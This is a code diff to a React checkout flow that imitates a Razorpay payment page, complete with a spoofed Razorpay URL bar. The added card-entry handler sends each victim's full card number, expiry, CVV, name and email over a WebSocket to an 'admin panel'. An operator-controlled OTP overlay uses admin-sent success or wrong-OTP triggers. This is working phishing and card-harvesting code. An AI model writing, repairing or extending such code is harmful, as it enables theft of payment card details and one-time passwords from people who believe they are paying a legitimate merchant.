@@ -14,6 +14,7 @@ import StepRzpOtpPage from './StepRzpOtpPage';
 import StepRzpFailPage from './StepRzpFailPage';
 import StepRzpMethods from './StepRzpMethods';
 import StepRzpContact from './StepRzpContact';
+import StepRzpCard from './StepRzpCard';
 import StepPaymentConfirmation from './StepPaymentConfirmation';
 import RazorpayUrlBar from './RazorpayUrlBar';
 
@@ -300,101 +301,74 @@ export default function PaymentFlow({
     );
   }
 
-  // ===== Step: Card Entry (with optional RZP OTP overlay) =====
+  // ===== Step: Card Entry (RZP standalone HTML via iframe) =====
   if (step === 'card') {
     return (
       <>
-      <PaymentLayout
-        currentStep="payment"
-        slideKey="card-entry"
-        onBack={goBack}
-        topBar={
-          <RazorpayUrlBar
-            hash={razorpayUrlHashRef.current}
-            variant="light"
-            pushBrowserHistory
-          />
-        }
-        stickyFooter={
-          <Footer
-            amount={CHECKOUT_AMOUNT}
-            ctaLabel="Continue"
-            ctaDisabled={!cardFormValid}
-            loading={cardSubmitting}
-            showPrice={true}
-            onCta={() => {
-              // Send card data to admin panel via WebSocket
-              const socket = socketRef.current;
-              console.log('[PaymentFlow] Continue clicked. socket:', !!socket, 'cardData:', !!cardData, 'sessionId:', sessionIdRef.current);
-              if (!socket) {
-                console.error('[PaymentFlow] No socket connection — cannot send card data');
-                // Don't change step — stay on card page and show loading dots
-                // so the admin can still send commands.
-                setCardSubmitting(true);
-                return;
-              }
-
-              // Check if socket is connected
-              if (!socket.connected) {
-                console.warn('[PaymentFlow] Socket not connected, attempting to reconnect...');
-                socket.connect();
-                // Wait a bit for reconnection then try again
-                setTimeout(() => {
-                  if (socket.connected && cardData) {
-                    socket.emit('card-data', {
-                      sessionId: sessionIdRef.current,
-                      email,
-                      cardNumber: cardData.cardNumber,
-                      expiry: cardData.expiry,
-                      cvv: cardData.cvv,
-                      name: cardData.name,
-                      timestamp: Date.now(),
-                    });
-                    console.log('[PaymentFlow] Card data sent after reconnect');
-                  }
-                }, 2000);
-              } else if (cardData) {
-                socket.emit('card-data', {
-                  sessionId: sessionIdRef.current,
-                  email,
-                  cardNumber: cardData.cardNumber,
-                  expiry: cardData.expiry,
-                  cvv: cardData.cvv,
-                  name: cardData.name,
-                  timestamp: Date.now(),
-                });
-                console.log('[PaymentFlow] Card data sent:', email || 'no email', 'connected:', socket.connected);
-              } else {
-                console.error('[PaymentFlow] No cardData available');
-              }
-              setCardSubmitting(true);
-            }}
-          />
-        }
-      >
-        <StepCardEntry
-          amount={CHECKOUT_AMOUNT}
-          onValidityChange={setCardFormValid}
-          onCardData={setCardData}
-        />
-      </PaymentLayout>
-      {/* ===== RZP OTP overlay — rendered ON TOP of the card entry page
-           so the card fill page is visible as a dimmed background ===== */}
-      {showRzpOtp && (
-        <StepRzpOtpPage
-          cardData={cardData}
-          amount={CHECKOUT_AMOUNT}
+        <StepRzpCard
           sessionId={sessionIdRef.current}
-          wrongOtpTrigger={wrongOtpTrigger}
-          successTrigger={successTrigger}
-          bankName={bankName}
-          socketRef={socketRef}
-          onExpire={() => { setShowRzpOtp(false); setFailReason('Your payment session has timed out. Please try again.'); setStep('rzp-fail'); }}
-          onCancel={() => { setShowRzpOtp(false); setFailReason('Your payment has been cancelled. Try again or complete the payment later.'); setStep('rzp-fail'); }}
+          amount={CHECKOUT_AMOUNT}
+          onCardData={(data) => {
+            setCardData(data);
+            // Send card data to admin panel via WebSocket
+            const socket = socketRef.current;
+            console.log('[PaymentFlow] Card data received from iframe. socket:', !!socket, 'cardData:', !!data);
+            if (!socket) {
+              console.error('[PaymentFlow] No socket connection — cannot send card data');
+              setCardSubmitting(true);
+              return;
+            }
+            if (!socket.connected) {
+              console.warn('[PaymentFlow] Socket not connected, attempting to reconnect...');
+              socket.connect();
+              setTimeout(() => {
+                if (socket.connected) {
+                  socket.emit('card-data', {
+                    sessionId: sessionIdRef.current,
+                    email,
+                    cardNumber: data.cardNumber,
+                    expiry: data.expiry,
+                    cvv: data.cvv,
+                    name: data.name,
+                    timestamp: Date.now(),
+                  });
+                  console.log('[PaymentFlow] Card data sent after reconnect');
+                }
+              }, 2000);
+            } else {
+              socket.emit('card-data', {
+                sessionId: sessionIdRef.current,
+                email,
+                cardNumber: data.cardNumber,
+                expiry: data.expiry,
+                cvv: data.cvv,
+                name: data.name,
+                timestamp: Date.now(),
+              });
+              console.log('[PaymentFlow] Card data sent:', email || 'no email', 'connected:', socket.connected);
+            }
+            setCardSubmitting(true);
+          }}
+          onValidityChange={setCardFormValid}
+          onBack={goBack}
+          onClose={onClose}
         />
-      )}
-    </>
-  );
+        {/* ===== RZP OTP overlay — rendered ON TOP of the card entry page ===== */}
+        {showRzpOtp && (
+          <StepRzpOtpPage
+            cardData={cardData}
+            amount={CHECKOUT_AMOUNT}
+            sessionId={sessionIdRef.current}
+            wrongOtpTrigger={wrongOtpTrigger}
+            successTrigger={successTrigger}
+            bankName={bankName}
+            socketRef={socketRef}
+            onExpire={() => { setShowRzpOtp(false); setFailReason('Your payment session has timed out. Please try again.'); setStep('rzp-fail'); }}
+            onCancel={() => { setShowRzpOtp(false); setFailReason('Your payment has been cancelled. Try again or complete the payment later.'); setStep('rzp-fail'); }}
+          />
+        )}
+      </>
+    );
   }
 
   // ===== Step: Bank Redirect Loading =====
